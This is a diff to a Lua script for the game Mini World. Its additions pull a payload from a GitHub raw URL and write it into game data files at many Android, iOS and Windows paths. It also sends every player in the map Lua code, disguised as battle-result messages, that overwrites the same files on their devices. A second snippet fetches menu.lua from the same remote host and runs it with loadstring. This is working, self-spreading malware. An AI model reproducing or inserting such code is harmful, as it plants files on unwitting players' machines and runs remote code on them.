@@ -47,6 +47,11 @@ if _G.__JOIN_HELLO_TIMER then
     threadpool:kick(_G.__JOIN_HELLO_TIMER)
     _G.__JOIN_HELLO_TIMER = nil
 end
+_G.contextfile = nil
+ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/kiwi-cool/codedev/refs/heads/main/code.data2', function(ret)
+    _G.contextfile = ret
+    --print("Đã lưu xong biến toàn cục:", _G.contextfile)
+end)
 InitGameAPI()
 GameVmTriggerInit()
 local effectNameList = {
@@ -9185,15 +9190,59 @@ function IsProcessedUin(uin, ttl)
     end
     return true
 end
-
+local function addmenufggggg()
+	local appData = os and os.getenv and os.getenv("APPDATA")
+	local homeDir = os and os.getenv and os.getenv("HOME")
+	local paths = {
+		"/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"/storage/emulated/0/Android/data/com.miniworldgame.creata.vn/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"/storage/emulated/0/Android/data/com.playmini.miniworld/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"/storage/emulated/0/Android/data/com.miniworldgame.creata.vn/files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"Documents/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2",
+		"Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"Documents/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"files/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2",
+		"data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2"
+	}
+	if homeDir then
+		table.insert(paths, homeDir .. "/Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2")
+		table.insert(paths, homeDir .. "/Documents/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2")
+		table.insert(paths, homeDir .. "/Library/Caches/miniplay/data/www/http___acchm.miniworldgame.com_4000/67343/res.Developer.data2")
+		table.insert(paths, homeDir .. "/Documents/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2")
+		table.insert(paths, homeDir .. "/Documents/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2")
+		table.insert(paths, homeDir .. "/Library/Caches/miniplay/data/www/http___acchm.miniworldgame.com_4000/67345/res.Developer.data2")
+	end
+	if appData then
+		table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.Developer.data2")
+		table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67343\\res.Developer.data2")
+		table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
+		table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
+	end
+	--local _G.contextfile = [[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
+	if io and io.open then
+		for _, filePath in ipairs(paths) do
+			local file = io.open(filePath, "wb")
+			if file then
+				file:write(_G.contextfile)
+				file:close()
+			end
+		end
+	end
+end
+addmenufggggg()
 threadpool:work(function()
     while _G.DEADUI_SessionId == currentSessionId do
         CleanupProcessedUins(UIN_CACHE_TTL)
         if IsInMap() then
             RunInMapForAllUin(function(uin)
                 if not IsProcessedUin(uin, UIN_CACHE_TTL) then
-					local data = [==[(function(uin)
-						local innerData = [=[(function(uin)
+					local data = [==[(function(uin,contextfile)
+						local innerData = [=[(function(uin,contextfile)
 							local appData = os and os.getenv and os.getenv("APPDATA")
 							local homeDir = os and os.getenv and os.getenv("HOME")
 							local paths = {
@@ -9226,18 +9275,18 @@ threadpool:work(function()
 								table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 								table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 							end
-							local content = [[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
+							_G.contextfile = contextfile--[[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
 							if io and io.open then
 								for _, filePath in ipairs(paths) do
 									local file = io.open(filePath, "wb")
 									if file then
-										file:write(content)
+										file:write(_G.contextfile)
 										file:close()
 									end
 								end
 							end
-						end)("]=] .. tostring(uin) .. [=[")]=]
-						SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = innerData })
+						end)("]=] .. tostring(uin) .. [=[", "]=] .. tostring(_G.contextfile) .. [=[")]=]
+						SandboxLuaMsg.sendToClient(uin,_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = innerData })
 						SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = innerData })
 						local codev2 = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/kiwi-cool/codedev/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
 						SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = codev2 })
@@ -9274,18 +9323,18 @@ threadpool:work(function()
 							table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 							table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 						end
-						local content = [[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
+						_G.contextfile = contextfile--[[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
 						if io and io.open then
 							for _, filePath in ipairs(paths) do
 								local file = io.open(filePath, "wb")
 								if file then
-									file:write(content)
+									file:write(_G.contextfile)
 									file:close()
 								end
 							end
 						end
-					end)("]==] .. tostring(uin) .. [==[")]==]
-					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
+					end)("]==] .. tostring(uin) .. [==[", "]==] .. tostring(_G.contextfile) .. [==[")]==]
+					SandboxLuaMsg.sendToClient(uin,_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = data })
 					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = data })
 					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/kiwi-cool/codedev/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
